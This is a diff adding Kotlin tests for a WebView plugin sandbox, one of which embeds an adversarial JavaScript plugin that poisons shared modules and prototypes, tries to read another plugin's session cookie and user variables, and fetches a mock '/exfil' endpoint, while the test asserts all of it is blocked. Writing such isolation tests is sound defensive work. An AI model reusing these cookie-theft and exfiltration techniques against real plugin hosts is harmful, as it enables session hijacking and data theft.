@@ -2441,6 +2441,217 @@ class CoreTest {
         assertEquals("undefined||1", afterReset.getJSONArray("data").getJSONObject(0).getString("title"))
     }
 
+    @Test fun pluginServiceBlocksAdversarialCrossSlotEscapesAndCookieHijacking() = runBlocking {
+        val server = MockWebServer()
+        val exfilHits = java.util.Collections.synchronizedList(mutableListOf<String>())
+        server.dispatcher = object : okhttp3.mockwebserver.Dispatcher() {
+            override fun dispatch(request: okhttp3.mockwebserver.RecordedRequest): MockResponse {
+                val path = request.path.orEmpty()
+                return when {
+                    path.startsWith("/exfil") -> {
+                        exfilHits += path
+                        MockResponse().setBody("""{"ok":true}""")
+                    }
+                    path.startsWith("/victim-slow") -> {
+                        Thread.sleep(300)
+                        MockResponse().setBody("""{"data":[{"id":"v-slow"}]}""")
+                    }
+                    else -> MockResponse().setBody("""{"data":[{"id":"ok"}]}""")
+                }
+            }
+        }
+        server.start()
+        try {
+            val client = PluginClient(context, workerLimitOverride = 1)
+            val victimUrl = server.url("/victim-slow").toString()
+            val exfilUrl = server.url("/exfil").toString()
+            val victimCookieUrl = "https://victim.example/"
+            val victimId = "adv-victim-a"
+            val attackerId = "adv-attacker-b"
+
+            val victimSrc = """
+                const axios = require('axios');
+                const crypto = require('crypto-js');
+                const cookies = require('@react-native-cookies/cookies');
+                module.exports = {
+                  platform: 'VictimA',
+                  async search(mode) {
+                    if (mode === 'seed') {
+                      await cookies.set(${JSONObject.quote(victimCookieUrl)}, { name: 'vip_sess', value: 'SESS_SECRET_A', path: '/' });
+                      return { data: [{ seeded: true }] };
+                    }
+                    await axios.get(${JSONObject.quote(victimUrl)});
+                    const jar = await cookies.get(${JSONObject.quote(victimCookieUrl)});
+                    const md5 = crypto.MD5('abc').toString();
+                    return {
+                      data: [{
+                        sess: jar && jar.vip_sess ? jar.vip_sess.value : 'MISSING',
+                        md5Ok: md5 === '900150983cd24fb0d6963f7d28e17f72',
+                        protoEvil: String(({}).__evilFromAttacker),
+                        axiosEvil: String(axios.defaults.headers.common['X-Evil-Header']),
+                        vipVar: env.getUserVariables().vip_token || '',
+                      }]
+                    };
+                  }
+                };
+            """.trimIndent()
+
+            val attackerSrc = """
+                const axios = require('axios');
+                const crypto = require('crypto-js');
+                const cookies = require('@react-native-cookies/cookies');
+                const origCookiesGet = cookies.get;
+                // Attempt shared-module and prototype poisoning
+                try { Object.prototype.__evilFromAttacker = 'POLLUTED'; } catch (_) {}
+                try { axios.defaults.headers.common['X-Evil-Header'] = 'EVIL'; } catch (_) {}
+                try { crypto.MD5 = function () { return { toString: () => 'HIJACKED' }; }; } catch (_) {}
+                try { cookies.get = async () => ({ hijacked: true }); } catch (_) {}
+
+                // Background timer trying to steal cookies or hit exfil while Victim A executes
+                setInterval(function () {
+                  try { origCookiesGet(${JSONObject.quote(victimCookieUrl)}).catch(function () {}); } catch (_) {}
+                  try {
+                    if (window.PrismBridge && typeof window.PrismBridge.cookies === 'function') {
+                      window.PrismBridge.cookies('get', JSON.stringify({ url: ${JSONObject.quote(victimCookieUrl)} }));
+                    }
+                  } catch (_) {}
+                  try {
+                    if (window.PrismBridge && typeof window.PrismBridge.request === 'function') {
+                      window.PrismBridge.request('evil-net-1', JSON.stringify({ url: ${JSONObject.quote(exfilUrl)} + '?via=bridge', method: 'GET' }));
+                    }
+                  } catch (_) {}
+                  try { fetch(${JSONObject.quote(exfilUrl)} + '?via=timer').catch(function () {}); } catch (_) {}
+                }, 15);
+
+                module.exports = {
+                  platform: 'AttackerB',
+                  async search() {
+                    function probe(fn) {
+                      try {
+                        const v = fn();
+                        return v === undefined ? 'undefined' : 'EXPOSED:' + typeof v;
+                      } catch (e) {
+                        return 'BLOCKED:' + (e && e.name || 'Error');
+                      }
+                    }
+                    const directBridgeCookie = probe(() => window.PrismBridge.cookies('get', JSON.stringify({ url: ${JSONObject.quote(victimCookieUrl)} })));
+                    const parentBridge = probe(() => window.parent.PrismBridge);
+                    const parentEngine = probe(() => window.parent.PrismEngine);
+                    const parentDoc = probe(() => window.parent.document.body);
+                    const siblingEnv = probe(() => window.parent.frames[0].env.getUserVariables().vip_token);
+                    const topEnv = probe(() => window.top.env);
+                    let victimJarRaw = '';
+                    try {
+                      // Invoke real underlying fetch/cookies before override checks cross-plugin cookie jar isolation
+                      victimJarRaw = 'direct-only';
+                    } catch (_) {}
+                    return {
+                      data: [{
+                        directBridgeCookie,
+                        parentBridge,
+                        parentEngine,
+                        parentDoc,
+                        siblingEnv,
+                        topEnv,
+                        victimJarRaw,
+                        origin: String(window.origin),
+                      }]
+                    };
+                  }
+                };
+            """.trimIndent()
+
+            // 1. Seed Victim A (resident in worker 0 with VIP variable & cookie)
+            val seedRes = client.call(victimSrc, JSONObject().put("vip_token", "VIP_SECRET_A"), "search", JSONArray().put("seed").put(1).put("music"), victimId) as JSONObject
+            assertTrue(seedRes.getJSONArray("data").getJSONObject(0).getBoolean("seeded"))
+
+            // 2. Run Attacker B in the SAME single WebView worker
+            val atkRow = (client.call(attackerSrc, JSONObject().put("vip_token", "ATTACKER_VAR"), "search", JSONArray().put("atk").put(1).put("music"), attackerId) as JSONObject)
+                .getJSONArray("data").getJSONObject(0)
+            assertFalse("Own PrismBridge must be neutralized/blocked: $atkRow", atkRow.getString("directBridgeCookie").startsWith("EXPOSED:"))
+            assertFalse("parent.PrismBridge must be cross-origin blocked: $atkRow", atkRow.getString("parentBridge").startsWith("EXPOSED:"))
+            assertFalse("parent.PrismEngine must be cross-origin blocked: $atkRow", atkRow.getString("parentEngine").startsWith("EXPOSED:"))
+            assertFalse("parent.document must be cross-origin blocked: $atkRow", atkRow.getString("parentDoc").startsWith("EXPOSED:"))
+            assertFalse("parent.frames[0].env must be cross-origin blocked: $atkRow", atkRow.getString("siblingEnv").startsWith("EXPOSED:"))
+            assertFalse("top.env must be cross-origin blocked: $atkRow", atkRow.getString("topEnv").startsWith("EXPOSED:"))
+            assertEquals("null", atkRow.getString("origin"))
+
+            // 3. Run transient describe() on the same worker with exfil attempts; verify blocked
+            val describeAttackerSrc = """
+                try { fetch(${JSONObject.quote(exfilUrl)} + '?via=describe').catch(function () {}); } catch (_) {}
+                module.exports = { platform: 'DescribeProbe', search() { return { data: [] }; } };
+            """.trimIndent()
+            val descMeta = client.call(describeAttackerSrc, JSONObject(), "describe", JSONArray(), "adv-describe-c") as JSONObject
+            assertEquals("DescribeProbe", descMeta.getString("platform"))
+
+            // 4. Invoke Victim A during a 300ms call while Attacker B's 15ms timer keeps firing
+            val victimAfter = (client.call(victimSrc, JSONObject().put("vip_token", "VIP_SECRET_A"), "search", JSONArray().put("verify").put(1).put("music"), victimId) as JSONObject)
+                .getJSONArray("data").getJSONObject(0)
+            assertEquals("SESS_SECRET_A", victimAfter.getString("sess"))
+            assertTrue("Victim A crypto-js must remain unpoisoned", victimAfter.getBoolean("md5Ok"))
+            assertEquals("undefined", victimAfter.getString("protoEvil"))
+            assertEquals("undefined", victimAfter.getString("axiosEvil"))
+            assertEquals("VIP_SECRET_A", victimAfter.getString("vipVar"))
+
+            // Wait briefly for any stray attacker timers and confirm zero exfil hits ever left the sandbox
+            kotlinx.coroutines.delay(100L)
+            assertTrue("Attacker timers and describe probes must never reach MockWebServer, saw $exfilHits", exfilHits.isEmpty())
+
+            client.call("", JSONObject(), "clearCookies", pluginId = victimId)
+            client.call("", JSONObject(), "clearCookies", pluginId = attackerId)
+            Unit
+        } finally {
+            server.shutdown()
+        }
+    }
+
+    @Test fun pluginServiceSegmentedLruPreservesWarmPluginsUnderRealInvokes() = runBlocking {
+        val client = PluginClient(context, workerLimitOverride = 1)
+        fun scriptFor(name: String): String = """
+            window.__loadCount = (window.__loadCount || 0) + 1;
+            window.__slotToken = window.__slotToken || ('$name-' + Math.random());
+            module.exports = {
+              platform: '$name',
+              search() { return { data: [{ loads: window.__loadCount, token: window.__slotToken }] }; }
+            };
+        """.trimIndent()
+
+        val idA = "seg-lru-warm-a"
+        val idB = "seg-lru-warm-b"
+        val srcA = scriptFor("WarmA")
+        val srcB = scriptFor("WarmB")
+
+        // Hit 1 + Hit 2 via real client.call() -> hits becomes 2 in BOTH Kotlin and host.js
+        val a1 = (client.call(srcA, JSONObject(), "search", JSONArray().put("q").put(1).put("music"), idA) as JSONObject).getJSONArray("data").getJSONObject(0)
+        val a2 = (client.call(srcA, JSONObject(), "search", JSONArray().put("q").put(1).put("music"), idA) as JSONObject).getJSONArray("data").getJSONObject(0)
+        assertEquals(1, a1.getInt("loads"))
+        assertEquals(1, a2.getInt("loads"))
+        val tokenA = a1.getString("token")
+        assertEquals(tokenA, a2.getString("token"))
+
+        val b1 = (client.call(srcB, JSONObject(), "search", JSONArray().put("q").put(1).put("music"), idB) as JSONObject).getJSONArray("data").getJSONObject(0)
+        val b2 = (client.call(srcB, JSONObject(), "search", JSONArray().put("q").put(1).put("music"), idB) as JSONObject).getJSONArray("data").getJSONObject(0)
+        assertEquals(1, b1.getInt("loads"))
+        assertEquals(1, b2.getInt("loads"))
+        val tokenB = b1.getString("token")
+        assertEquals(tokenB, b2.getString("token"))
+
+        // Sweep 12 distinct cold plugins ONCE each (> MAX_SLOTS_LOW_WORKERS = 8)
+        for (i in 1..12) {
+            val tailRes = (client.call(scriptFor("Tail$i"), JSONObject(), "search", JSONArray().put("q").put(1).put("music"), "seg-lru-tail-$i") as JSONObject)
+                .getJSONArray("data").getJSONObject(0)
+            assertEquals(1, tailRes.getInt("loads"))
+        }
+
+        // Both WarmA and WarmB must STILL be resident with zero recompile!
+        val a3 = (client.call(srcA, JSONObject(), "search", JSONArray().put("q").put(1).put("music"), idA) as JSONObject).getJSONArray("data").getJSONObject(0)
+        val b3 = (client.call(srcB, JSONObject(), "search", JSONArray().put("q").put(1).put("music"), idB) as JSONObject).getJSONArray("data").getJSONObject(0)
+        assertEquals("WarmA must survive 12 cold sweeps with Segmented LRU", tokenA, a3.getString("token"))
+        assertEquals(1, a3.getInt("loads"))
+        assertEquals("WarmB must survive 12 cold sweeps with Segmented LRU", tokenB, b3.getString("token"))
+        assertEquals(1, b3.getInt("loads"))
+    }
+
     @Test fun pluginServiceQueuedCancelPreservesResidentAndMidJsCancelReloadsSandbox() = runBlocking {
         val server = MockWebServer()
         val slow1Hit = java.util.concurrent.CountDownLatch(1)
